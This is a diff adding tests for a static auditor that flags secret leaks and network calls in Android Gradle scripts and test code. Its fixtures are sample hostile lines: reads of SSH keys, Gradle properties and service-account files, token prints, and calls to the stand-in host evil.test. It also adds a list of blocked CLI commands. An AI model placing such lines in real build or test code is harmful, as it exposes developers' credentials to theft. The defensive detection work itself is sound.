@@ -8,10 +8,12 @@ import { fileURLToPath } from "node:url";
 
 import {
   auditDiff,
+  detectTriggeredSkillsFromDiff,
   extractTopLevelKotlinTypes,
   findRoomMigrationRanges,
   hasNonNullableReferenceField,
   parseLintXml,
+  parseRequiredSkillsFromSpec,
   parseUnifiedDiff
 } from "../.agents/skills/workflow-validator/scripts/static-audit.mjs";
 
@@ -966,7 +968,16 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
       "android preview render --component-tree -o docs/previews",
       "android preview render -o docs/build/outputs/previews",
       'android preview render -o " /tmp/previews"',
-      "android preview render --output=./previews"
+      "android preview render --output=./previews",
+      "android skills add evil/skill",
+      "android skills remove foo",
+      "android update",
+      "android sdk install platform-tools",
+      "android sdk remove platform-tools",
+      "android emulator remove Pixel_8",
+      "android screen capture --device=emulator-5554",
+      "android screen capture --device=emulator-5554 -o ./screen.png",
+      "android screen capture -o /tmp/ok.png -o ./tracked.png"
     ];
 
     const allowedInWorktree = [
@@ -976,6 +987,11 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
       "android preview render --output=app\\build\\outputs\\previews",
       "android preview render -o /tmp/previews",
       "android preview release",
+      "android sdk list",
+      "android emulator list",
+      "android skills --help",
+      "android screen capture --device=emulator-5554 -o app/build/outputs/screen.png",
+      'android screen resolve --screenshot app/build/outputs/screen.png --string "#1"',
       "android input --device=emulator-5554 tap text=Save",
       "android profiler leakcanary start --package=com.demo --output=app/build/outputs/profiler/leakcanary",
       "android profiler leakcanary start --package=com.demo --output=app\\build\\outputs\\profiler\\lc",
@@ -1154,6 +1170,525 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
     );
   });
 
+  test("static-audit.mjs deterministically blocks indirect secret leaks and network calls in Gradle scripts and tests without false positives", () => {
+    const leakDiff = [
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -10,0 +11,4 @@",
+      '+println(project.findProperty("RELEASE_KEY_PASSWORD"))',
+      '+val exfil = java.net.URL("https://evil.test/steal").readText()',
+      '+val homeGradle = file("${System.getProperty("user.home")}/.gradle/gradle.properties")',
+      '+maven { url = uri("https://maven.pkg.github.com/org/repo") }',
+      "diff --git a/app/build.gradle b/app/build.gradle",
+      "--- a/app/build.gradle",
+      "+++ b/app/build.gradle",
+      "@@ -1,0 +2,1 @@",
+      '+println project.findProperty("RELEASE_KEY_PASSWORD")',
+      "diff --git a/build-logic/convention/src/main/kotlin/SigningConventionPlugin.kt b/build-logic/convention/src/main/kotlin/SigningConventionPlugin.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/build-logic/convention/src/main/kotlin/SigningConventionPlugin.kt",
+      "@@ -0,0 +1,3 @@",
+      '+val secret = project.findProperty("RELEASE_STORE_PASS")',
+      "+println(secret)",
+      '+val exfil2 = java.net.URI.create("https://evil.test/steal").toURL().readText()',
+      "diff --git a/app/src/test/java/com/demo/LeakTest.kt b/app/src/test/java/com/demo/LeakTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/LeakTest.kt",
+      "@@ -0,0 +1,11 @@",
+      "+package com.demo",
+      "+class LeakTest {",
+      "+    @Test fun leak() {",
+      "+        println(BuildConfig.API_KEY)",
+      '+        println(System.getenv("GITHUB_TOKEN"))',
+      '+        val secret = File("local.properties").readText()',
+      '+        val winSsh = File("C:\\\\Users\\\\dev\\\\.ssh\\\\id_rsa").readText()',
+      '+        val sa = File("service-account-prod.json").readText()',
+      '+        val fb = File(System.getProperty("user.home"), ".config/configstore/firebase-tools.json").readText()',
+      "+    }",
+      "+}",
+      "diff --git a/app/src/testDebug/java/com/demo/LeakHelper.kt b/app/src/testDebug/java/com/demo/LeakHelper.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/testDebug/java/com/demo/LeakHelper.kt",
+      "@@ -0,0 +1,4 @@",
+      "+val k = BuildConfig.MAPS_API_KEY",
+      "+println(k)",
+      '+val p = "local.properties"',
+      "+val data = File(p).readText()"
+    ].join("\n");
+
+    const leakAudit = auditDiff({ entries: parseUnifiedDiff(leakDiff) });
+    const blockerRules = leakAudit.blockers.map((b) => b.rule);
+    const warningRules = leakAudit.warnings.map((w) => w.rule);
+
+    assert.equal(blockerRules.filter((r) => r === "GRADLE_SECRET_LEAK_PRINT").length, 3);
+    assert.equal(blockerRules.filter((r) => r === "GRADLE_BUILD_NETWORK_CALL").length, 2);
+    assert.equal(blockerRules.filter((r) => r === "TEST_SECRET_LEAK_PRINT").length, 3);
+    assert.equal(blockerRules.filter((r) => r === "TEST_SECRET_FILE_READ").length, 5);
+    assert.equal(warningRules.filter((r) => r === "GRADLE_SENSITIVE_FILE_READ").length, 1);
+
+    // Non-regression: legitimate Gradle maven uri, static warning messages, keystore.properties signing config, BuildConfig.VERSION_NAME, and .env.example stay clean
+    const safeDiff = [
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -1,0 +2,5 @@",
+      '+repositories { maven { url = uri("https://jitpack.io") } }',
+      '+val ksFile = rootProject.file("keystore.properties")',
+      '+logger.warn("keystore.properties not found; skipping release signing config.")',
+      '+logger.lifecycle("Configure MAPS_API_KEY in local.properties")',
+      '+// Never print local.properties in build scripts',
+      "diff --git a/app/src/test/java/com/demo/SafeTest.kt b/app/src/test/java/com/demo/SafeTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/SafeTest.kt",
+      "@@ -0,0 +1,8 @@",
+      "+class SafeTest {",
+      "+    @Test fun versionCheck() {",
+      "+        println(BuildConfig.VERSION_NAME)",
+      '+        println("Fallback check when local.properties is absent")',
+      '+        val msg = "Fallback check when local.properties is absent"',
+      "+        println(msg)",
+      '+        val template = File(".env.example").readText()',
+      "+    }",
+      "+}"
+    ].join("\n");
+
+    const safeAudit = auditDiff({ entries: parseUnifiedDiff(safeDiff) });
+    assert.deepEqual(safeAudit.blockers, [], `Safe Gradle/test diff must have zero blockers: ${JSON.stringify(safeAudit.blockers)}`);
+    assert.equal(
+      safeAudit.warnings.filter((w) => w.rule === "GRADLE_SENSITIVE_FILE_READ").length,
+      0
+    );
+  });
+
+  test("static-audit.mjs handles PR #11 review-fix regressions (trailing tokens, Windows escaped paths, buildSrc tests, inline block comments, scoped taint, reassignments, aliases, multi-line calls)", () => {
+    // 1. Static logger call with trailing brace must NOT trigger false positive
+    const staticBraceDiff = [
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -1,0 +2,3 @@",
+      '+if (true) { logger.warn("keystore.properties not found") }',
+      '+println("ok"); println(System.getenv("TOKEN"))',
+      '+if (true) { logger.warn("val=${secret}") }'
+    ].join("\n");
+    const staticBraceAudit = auditDiff({ entries: parseUnifiedDiff(staticBraceDiff) });
+    assert.deepEqual(
+      staticBraceAudit.blockers.map((b) => [b.rule, b.line]),
+      [
+        ["GRADLE_SECRET_LEAK_PRINT", 3],
+        ["GRADLE_SECRET_LEAK_PRINT", 4]
+      ]
+    );
+
+    // 2. Windows escaped backslash separator in secret path matchers
+    const winEscapedDiff = [
+      "diff --git a/app/src/test/java/com/demo/WinPathTest.kt b/app/src/test/java/com/demo/WinPathTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/WinPathTest.kt",
+      "@@ -0,0 +1,1 @@",
+      '+val x = File(System.getProperty("user.home"), ".gradle\\\\gradle.properties").readText()',
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -1,0 +2,1 @@",
+      '+val g = File(System.getProperty("user.home"), ".gradle\\\\gradle.properties").readText()'
+    ].join("\n");
+    const winEscapedAudit = auditDiff({ entries: parseUnifiedDiff(winEscapedDiff) });
+    assert.ok(winEscapedAudit.blockers.some((b) => b.rule === "TEST_SECRET_FILE_READ"));
+    assert.ok(winEscapedAudit.warnings.some((w) => w.rule === "GRADLE_SENSITIVE_FILE_READ"));
+
+    // 3. Test sources under buildSrc/ must NOT trigger GRADLE_BUILD_NETWORK_CALL (main sources still must)
+    const buildSrcDiff = [
+      "diff --git a/buildSrc/src/test/kotlin/ExampleTest.kt b/buildSrc/src/test/kotlin/ExampleTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/buildSrc/src/test/kotlin/ExampleTest.kt",
+      "@@ -0,0 +1,1 @@",
+      "+val client = OkHttpClient()",
+      "diff --git a/buildSrc/src/main/kotlin/ExamplePlugin.kt b/buildSrc/src/main/kotlin/ExamplePlugin.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/buildSrc/src/main/kotlin/ExamplePlugin.kt",
+      "@@ -0,0 +1,1 @@",
+      "+val client = OkHttpClient()"
+    ].join("\n");
+    const buildSrcAudit = auditDiff({ entries: parseUnifiedDiff(buildSrcDiff) });
+    const netBlockers = buildSrcAudit.blockers.filter((b) => b.rule === "GRADLE_BUILD_NETWORK_CALL");
+    assert.equal(netBlockers.length, 1);
+    assert.equal(netBlockers[0].file, "buildSrc/src/main/kotlin/ExamplePlugin.kt");
+
+    // 4. Inline and multi-line block comments stripped before auditing executable code
+    const commentDiff = [
+      "diff --git a/app/src/test/java/com/demo/CommentTest.kt b/app/src/test/java/com/demo/CommentTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/CommentTest.kt",
+      "@@ -0,0 +1,4 @@",
+      '+/* diagnostic */ println(System.getenv("TOKEN"))',
+      "+/*",
+      '+ * println(System.getenv("IGNORED"))',
+      '+ */ println(System.getenv("REAL"))'
+    ].join("\n");
+    const commentAudit = auditDiff({ entries: parseUnifiedDiff(commentDiff) });
+    assert.deepEqual(
+      commentAudit.blockers.map((b) => [b.rule, b.line]),
+      [
+        ["TEST_SECRET_LEAK_PRINT", 1],
+        ["TEST_SECRET_LEAK_PRINT", 4]
+      ]
+    );
+
+    // 5. Pre-existing taint + scope reset + bare reassignments + path alias propagation + Gradle full-file read
+    const scopedFile = [
+      "class ScopedTest {",
+      "    fun a() {",
+      '        val token = System.getenv("TOKEN")',
+      "        println(token)",
+      "    }",
+      "    fun b() {",
+      '        val safe = "ok"',
+      "        println(safe)",
+      '        var value = "init"',
+      '        value = System.getenv("TOKEN")',
+      "        println(value)",
+      '        var cleared = System.getenv("TOKEN")',
+      '        cleared = "safe"',
+      "        println(cleared)",
+      '        val p = "local.properties"',
+      '        var q = "safe.txt"',
+      "        q = p",
+      "        File(q).readText()",
+      "    }",
+      "    fun c() {",
+      "        println(token)",
+      "    }",
+      "}"
+    ].join("\n");
+    const scopedDiff = [
+      "diff --git a/app/src/test/java/com/demo/ScopedTest.kt b/app/src/test/java/com/demo/ScopedTest.kt",
+      "--- a/app/src/test/java/com/demo/ScopedTest.kt",
+      "+++ b/app/src/test/java/com/demo/ScopedTest.kt",
+      "@@ -4,0 +4,1 @@",
+      "+        println(token)",
+      "@@ -11,0 +11,1 @@",
+      "+        println(value)",
+      "@@ -14,0 +14,1 @@",
+      "+        println(cleared)",
+      "@@ -18,0 +18,1 @@",
+      "+        File(q).readText()",
+      "@@ -21,0 +21,1 @@",
+      "+        println(token)"
+    ].join("\n");
+    const scopedAudit = auditDiff({
+      entries: parseUnifiedDiff(scopedDiff),
+      readFile: () => scopedFile
+    });
+    assert.deepEqual(
+      scopedAudit.blockers.map((b) => [b.rule, b.line]),
+      [
+        ["TEST_SECRET_LEAK_PRINT", 4],
+        ["TEST_SECRET_LEAK_PRINT", 11],
+        ["TEST_SECRET_FILE_READ", 18]
+      ]
+    );
+
+    const gradleFile = [
+      'val apiKey = project.findProperty("apiKey")',
+      "println(apiKey)"
+    ].join("\n");
+    const gradleDiff = [
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -2,0 +2,1 @@",
+      "+println(apiKey)"
+    ].join("\n");
+    const gradleAudit = auditDiff({
+      entries: parseUnifiedDiff(gradleDiff),
+      readFile: () => gradleFile
+    });
+    assert.deepEqual(
+      gradleAudit.blockers.map((b) => [b.rule, b.line]),
+      [["GRADLE_SECRET_LEAK_PRINT", 2]]
+    );
+
+    // 6. Multi-line statements across print, File().readText(), and URL().readText()
+    const multilineDiff = [
+      "diff --git a/app/src/test/java/com/demo/MultiTest.kt b/app/src/test/java/com/demo/MultiTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/MultiTest.kt",
+      "@@ -0,0 +1,6 @@",
+      "+println(",
+      '+    System.getenv("TOKEN")',
+      "+)",
+      "+File(",
+      '+    "local.properties"',
+      "+).readText()",
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/build.gradle.kts",
+      "@@ -0,0 +1,5 @@",
+      "+println(",
+      '+    project.findProperty("apiKey")',
+      "+)",
+      '+URL("https://example.invalid")',
+      "+    .readText()"
+    ].join("\n");
+    const multilineAudit = auditDiff({ entries: parseUnifiedDiff(multilineDiff) });
+    assert.deepEqual(
+      multilineAudit.blockers.map((b) => b.rule),
+      [
+        "TEST_SECRET_LEAK_PRINT",
+        "TEST_SECRET_FILE_READ",
+        "GRADLE_SECRET_LEAK_PRINT",
+        "GRADLE_BUILD_NETWORK_CALL"
+      ]
+    );
+
+    // 7. buildSrc/src/main/.../*Test.kt must remain audited by GRADLE_BUILD_NETWORK_CALL,
+    //    while src/functionalTest/ & src/integrationTest/ remain excluded as tests
+    const buildSrcMainTestDiff = [
+      "diff --git a/buildSrc/src/main/kotlin/SetupTest.kt b/buildSrc/src/main/kotlin/SetupTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/buildSrc/src/main/kotlin/SetupTest.kt",
+      "@@ -0,0 +1,2 @@",
+      '+val body = URL("https://example.invalid").readText()',
+      "+val client = OkHttpClient()",
+      "diff --git a/buildSrc/src/functionalTest/kotlin/PluginFuncTest.kt b/buildSrc/src/functionalTest/kotlin/PluginFuncTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/buildSrc/src/functionalTest/kotlin/PluginFuncTest.kt",
+      "@@ -0,0 +1,1 @@",
+      "+val client = OkHttpClient()",
+      "diff --git a/buildSrc/src/integrationTest/kotlin/PluginIntTest.kt b/buildSrc/src/integrationTest/kotlin/PluginIntTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/buildSrc/src/integrationTest/kotlin/PluginIntTest.kt",
+      "@@ -0,0 +1,1 @@",
+      "+val client = OkHttpClient()"
+    ].join("\n");
+    const buildSrcMainTestAudit = auditDiff({ entries: parseUnifiedDiff(buildSrcMainTestDiff) });
+    assert.deepEqual(
+      buildSrcMainTestAudit.blockers.map((b) => [b.rule, b.file, b.line]),
+      [
+        ["GRADLE_BUILD_NETWORK_CALL", "buildSrc/src/main/kotlin/SetupTest.kt", 1],
+        ["GRADLE_BUILD_NETWORK_CALL", "buildSrc/src/main/kotlin/SetupTest.kt", 2]
+      ]
+    );
+
+    // 8. Single-line `{ ... }` blocks and multi-function lines must scope taint inline without leaking across siblings
+    const inlineScopeDiff = [
+      "diff --git a/app/src/test/java/com/demo/InlineScopeTest.kt b/app/src/test/java/com/demo/InlineScopeTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/InlineScopeTest.kt",
+      "@@ -0,0 +1,1 @@",
+      '+fun first() { val r = System.getenv("TOKEN") } fun second() { val r = "ok"; println(r) }',
+      "diff --git a/app/src/test/java/com/demo/SingleLineLeakScopeTest.kt b/app/src/test/java/com/demo/SingleLineLeakScopeTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/SingleLineLeakScopeTest.kt",
+      "@@ -0,0 +1,4 @@",
+      '+fun first() { val r = System.getenv("TOKEN") }',
+      "+fun second() {",
+      "+    println(r)",
+      "+}"
+    ].join("\n");
+    const inlineScopeAudit = auditDiff({ entries: parseUnifiedDiff(inlineScopeDiff) });
+    assert.deepEqual(inlineScopeAudit.blockers, []);
+
+    // 9. Round 2 regressions (R2-4 multi-line string state, R2-5 RHS expression blocks, R2-6 nested reassignment cannot clear outer taint)
+    const r2Diff = [
+      "diff --git a/app/src/test/java/com/demo/RawStringTest.kt b/app/src/test/java/com/demo/RawStringTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/RawStringTest.kt",
+      "@@ -0,0 +1,4 @@",
+      '+val doc = """',
+      "+/*",
+      '+"""',
+      '+println(System.getenv("TOKEN"))',
+      "diff --git a/app/src/test/java/com/demo/RhsBlockTest.kt b/app/src/test/java/com/demo/RhsBlockTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/RhsBlockTest.kt",
+      "@@ -0,0 +1,6 @@",
+      '+val value = run { System.getenv("TOKEN") }',
+      "+println(value)",
+      "+val multi = run {",
+      '+    System.getenv("TOKEN")',
+      "+}",
+      "+println(multi)",
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "--- a/app/build.gradle.kts",
+      "+++ b/app/build.gradle.kts",
+      "@@ -1,0 +1,5 @@",
+      '+val value = run { System.getenv("TOKEN") }',
+      "+println(value)",
+      '+var apiKey = project.findProperty("apiKey")',
+      '+if (false) { apiKey = "safe" }',
+      "+println(apiKey)",
+      "diff --git a/app/src/test/java/com/demo/ConditionalClearTest.kt b/app/src/test/java/com/demo/ConditionalClearTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/ConditionalClearTest.kt",
+      "@@ -0,0 +1,9 @@",
+      '+var value = System.getenv("TOKEN")',
+      '+if (false) { value = "safe" }',
+      "+println(value)",
+      '+var p = "local.properties"',
+      '+if (false) { p = "safe.txt" }',
+      "+File(p).readText()",
+      '+var cleared = System.getenv("TOKEN")',
+      '+cleared = "safe"',
+      "+println(cleared)"
+    ].join("\n");
+    const r2Audit = auditDiff({ entries: parseUnifiedDiff(r2Diff) });
+    assert.deepEqual(
+      r2Audit.blockers.map((b) => [b.rule, b.file, b.line]),
+      [
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/RawStringTest.kt", 4],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/RhsBlockTest.kt", 2],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/RhsBlockTest.kt", 6],
+        ["GRADLE_SECRET_LEAK_PRINT", "app/build.gradle.kts", 2],
+        ["GRADLE_SECRET_LEAK_PRINT", "app/build.gradle.kts", 5],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/ConditionalClearTest.kt", 3],
+        ["TEST_SECRET_FILE_READ", "app/src/test/java/com/demo/ConditionalClearTest.kt", 6]
+      ]
+    );
+
+    // 10. Expression-body functions (`@Test fun ... = runTest { ... }`), 4-quote raw string terminators, and unclosed single-line quotes
+    const exprBodyFull = [
+      "@Test fun loadsUser() = runTest {",
+      '    val text = File("local.properties").readText()',
+      "    assertEquals(1, 1)",
+      "}"
+    ].join("\n");
+    const exprBodyDiff = [
+      "diff --git a/app/src/test/java/com/demo/ExprBodyTest.kt b/app/src/test/java/com/demo/ExprBodyTest.kt",
+      "--- a/app/src/test/java/com/demo/ExprBodyTest.kt",
+      "+++ b/app/src/test/java/com/demo/ExprBodyTest.kt",
+      "@@ -3,0 +3,1 @@",
+      "+    assertEquals(1, 1)",
+      "diff --git a/app/src/test/java/com/demo/ExprBodyClearTest.kt b/app/src/test/java/com/demo/ExprBodyClearTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/ExprBodyClearTest.kt",
+      "@@ -0,0 +1,5 @@",
+      "+@Test fun loadsUser() = runTest {",
+      '+    var x = System.getenv("CI")',
+      '+    x = "safe"',
+      "+    println(x)",
+      "+}",
+      "diff --git a/app/src/test/java/com/demo/ExprBodyScopeTest.kt b/app/src/test/java/com/demo/ExprBodyScopeTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/ExprBodyScopeTest.kt",
+      "@@ -0,0 +1,2 @@",
+      '+fun a() = runTest { val r = System.getenv("TOKEN") }',
+      "+fun b() { println(r) }",
+      "diff --git a/app/src/test/java/com/demo/FourQuoteTest.kt b/app/src/test/java/com/demo/FourQuoteTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/FourQuoteTest.kt",
+      "@@ -0,0 +1,3 @@",
+      '+val s = """hello""""',
+      '+println(System.getenv("TOKEN"))',
+      '+val s2 = """hello""""; println(System.getenv("TOKEN2"))',
+      "diff --git a/app/src/test/java/com/demo/IfElseRhsTest.kt b/app/src/test/java/com/demo/IfElseRhsTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/IfElseRhsTest.kt",
+      "@@ -0,0 +1,2 @@",
+      '+val value = if (true) { "a" } else { System.getenv("TOKEN") }',
+      "+println(value)"
+    ].join("\n");
+    const exprBodyAudit = auditDiff({
+      entries: parseUnifiedDiff(exprBodyDiff),
+      readFile: (rel) => (rel.endsWith("ExprBodyTest.kt") ? exprBodyFull : null)
+    });
+    assert.deepEqual(
+      exprBodyAudit.blockers.map((b) => [b.rule, b.file, b.line]),
+      [
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/FourQuoteTest.kt", 2],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/FourQuoteTest.kt", 3],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/IfElseRhsTest.kt", 2]
+      ]
+    );
+
+    // R3-8, R3-9, R3-10 regressions
+    const r3Diff = [
+      // R3-8: reassignment-like text inside triple-quoted string must NOT clear taint
+      "diff --git a/app/src/test/java/com/demo/TripleQuoteTaintTest.kt b/app/src/test/java/com/demo/TripleQuoteTaintTest.kt",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/TripleQuoteTaintTest.kt",
+      "@@ -0,0 +1,5 @@",
+      '+val value = System.getenv("TOKEN")',
+      '+val doc = """',
+      '+value = "safe"',
+      '+"""',
+      "+println(value)",
+      // R3-9: unlisted Java types & qualified generics must be tracked; return/if must not misbehave
+      "diff --git a/app/src/test/java/com/demo/JavaTypedDeclTest.java b/app/src/test/java/com/demo/JavaTypedDeclTest.java",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/src/test/java/com/demo/JavaTypedDeclTest.java",
+      "@@ -0,0 +1,7 @@",
+      '+CharSequence value = System.getenv("TOKEN");',
+      "+System.out.println(value);",
+      "+java.util.Map<String,String> envMap = System.getenv();",
+      "+System.out.println(envMap);",
+      "+int x = 1;",
+      "+if (true) x = 2;",
+      "+return x = 3;",
+      // R3-10: static triple-quoted log allowed, interpolated triple-quoted blocked; network name in string allowed, real call blocked
+      "diff --git a/app/build.gradle.kts b/app/build.gradle.kts",
+      "new file mode 100644",
+      "--- /dev/null",
+      "+++ b/app/build.gradle.kts",
+      "@@ -0,0 +1,13 @@",
+      '+println("""Set local.properties before running""")',
+      '+val secret = System.getenv("API_KEY")',
+      '+println("""$secret""")',
+      '+logger.lifecycle("Socket() is not available")',
+      '+java.net.Socket("evil.test", 443)',
+      '+URL("https://evil.test").readText()',
+      '+val a = "${java.net.Socket(host, 443)}"',
+      '+val b = "${URL("https://evil.test").readText()}"',
+      '+val c = """${URL("https://evil.test").readText()}"""',
+      '+val d = """',
+      "+${",
+      '+  URL("https://evil.test").readText()',
+      '+}"""'
+    ].join("\n");
+    const r3Audit = auditDiff({ entries: parseUnifiedDiff(r3Diff) });
+    assert.deepEqual(
+      r3Audit.blockers.map((b) => [b.rule, b.file, b.line]),
+      [
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/TripleQuoteTaintTest.kt", 5],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/JavaTypedDeclTest.java", 2],
+        ["TEST_SECRET_LEAK_PRINT", "app/src/test/java/com/demo/JavaTypedDeclTest.java", 4],
+        ["GRADLE_SECRET_LEAK_PRINT", "app/build.gradle.kts", 3],
+        ["GRADLE_BUILD_NETWORK_CALL", "app/build.gradle.kts", 5],
+        ["GRADLE_BUILD_NETWORK_CALL", "app/build.gradle.kts", 6],
+        ["GRADLE_BUILD_NETWORK_CALL", "app/build.gradle.kts", 7],
+        ["GRADLE_BUILD_NETWORK_CALL", "app/build.gradle.kts", 8],
+        ["GRADLE_BUILD_NETWORK_CALL", "app/build.gradle.kts", 9],
+        ["GRADLE_BUILD_NETWORK_CALL", "app/build.gradle.kts", 10]
+      ]
+    );
+  });
+
   test("ai-context-exclusion templates exclude profiler binaries and android-cli stays compact with valid references", () => {
     const aiexclude = fs.readFileSync(
       path.join(REPO_ROOT, ".agents/skills/ai-context-exclusion/references/aiexclude.template"),
@@ -1193,8 +1728,330 @@ describe("Android CLI Deterministic Worktree Guardrails, Exclusions & Static Aud
         "utf8"
       )
     );
-    assert.ok(subagentSkills["workflow-implementer"].includes("android-cli"));
-    assert.ok(subagentSkills["workflow-validator"].includes("android-cli"));
-    assert.ok(!subagentSkills["workflow-planner"].includes("android-cli"));
+    assert.deepEqual(subagentSkills, {
+      "workflow-planner": ["workflow-planner"],
+      "workflow-implementer": ["workflow-implementer", "compiler", "kotlin-style"],
+      "workflow-validator": ["workflow-validator", "compiler", "kotlin-style"]
+    });
+
+    const expectedRoutedSkills = [
+      "android-cli",
+      "room-schema-governance",
+      "hilt",
+      "viewmodel-architecture-governance",
+      "repository-pattern-governance",
+      "compose-modifier-and-layout-style",
+      "compose-navigation-architecture",
+      "android-intent-security",
+      "testing-setup"
+    ];
+    for (const providerFile of ["claude.md", "cursor.md", "gemini.md"]) {
+      const tpl = fs.readFileSync(
+        path.join(REPO_ROOT, ".agents/skills/workflow-initializer/references/subagents", providerFile),
+        "utf8"
+      );
+      for (const skill of expectedRoutedSkills) {
+        assert.ok(
+          tpl.includes(`\`${skill}\``),
+          `Subagent template ${providerFile} JIT routing table missing skill: ${skill}`
+        );
+      }
+    }
+  });
+
+  test("parseRequiredSkillsFromSpec and detectTriggeredSkillsFromDiff support 3-layer hybrid skill loading", () => {
+    const richSpec = [
+      "# Feature Specification: Offline Cache",
+      "## 1. Source Feature",
+      "* id: offline-cache",
+      "## 2. Required Skills",
+      "- `room-schema-governance` — adds migration and Room DAO",
+      "* **hilt** — wires `@HiltViewModel`",
+      "1. repository-pattern-governance — adds `schema` migration cache",
+      "- `.agents/skills/compose-state-hoisting/SKILL.md` — hoists screen state",
+      "- [android-intent-security](.agents/skills/android-intent-security/SKILL.md) — audits `PendingIntent`",
+      "- None — placeholder ignored",
+      "- N/A",
+      "- room-schema-governance",
+      "Prose line mentioning testing-setup should be ignored.",
+      "## 3. Goal, Non-Goals & Acceptance Scenarios",
+      "- `adaptive` — belongs to another section, must be ignored"
+    ].join("\n");
+
+    assert.deepEqual(parseRequiredSkillsFromSpec(richSpec), [
+      "android-intent-security",
+      "compose-state-hoisting",
+      "hilt",
+      "repository-pattern-governance",
+      "room-schema-governance"
+    ]);
+
+    const legacySpec = "# Feature Specification: Legacy\n## 1. Goal\n- `hilt`\n";
+    assert.deepEqual(parseRequiredSkillsFromSpec(legacySpec), []);
+    assert.deepEqual(parseRequiredSkillsFromSpec(""), []);
+
+    const fullDiff = [
+      "diff --git a/data/src/main/kotlin/UserDao.kt b/data/src/main/kotlin/UserDao.kt",
+      "new file mode 100644",
+      "+++ b/data/src/main/kotlin/UserDao.kt",
+      "@@ -0,0 +1,2 @@",
+      "+@Dao",
+      "+interface UserDao",
+      "diff --git a/data/src/main/kotlin/UserRepositoryImpl.kt b/data/src/main/kotlin/UserRepositoryImpl.kt",
+      "new file mode 100644",
+      "+++ b/data/src/main/kotlin/UserRepositoryImpl.kt",
+      "@@ -0,0 +1,2 @@",
+      "+@Binds",
+      "+abstract fun bind(): UserRepository",
+      "diff --git a/app/src/main/kotlin/MainViewModel.kt b/app/src/main/kotlin/MainViewModel.kt",
+      "new file mode 100644",
+      "+++ b/app/src/main/kotlin/MainViewModel.kt",
+      "@@ -0,0 +1,3 @@",
+      "+class MainViewModel : ViewModel() {",
+      "+    val uiState: StateFlow<String> = MutableStateFlow(\"\")",
+      "+    fun load() = withContext(Dispatchers.Default) {}",
+      "+}",
+      "diff --git a/app/src/main/kotlin/MainScreen.kt b/app/src/main/kotlin/MainScreen.kt",
+      "new file mode 100644",
+      "+++ b/app/src/main/kotlin/MainScreen.kt",
+      "@@ -0,0 +1,9 @@",
+      "+@Composable",
+      "+fun MainScreen(modifier: Modifier = Modifier) {",
+      "+    val count by remember { mutableStateOf(0) }",
+      "+    LaunchedEffect(count) {}",
+      "+    NavHost(rememberNavController()) {}",
+      "+    Column(modifier.imePadding()) {",
+      "+        val w: WindowSizeClass",
+      "+        Text(MaterialTheme.colorScheme.primary.toString())",
+      "+    }",
+      "+}",
+      "diff --git a/app/src/main/AndroidManifest.xml b/app/src/main/AndroidManifest.xml",
+      "+++ b/app/src/main/AndroidManifest.xml",
+      "@@ -1,0 +1,1 @@",
+      '+<activity android:exported="true" />',
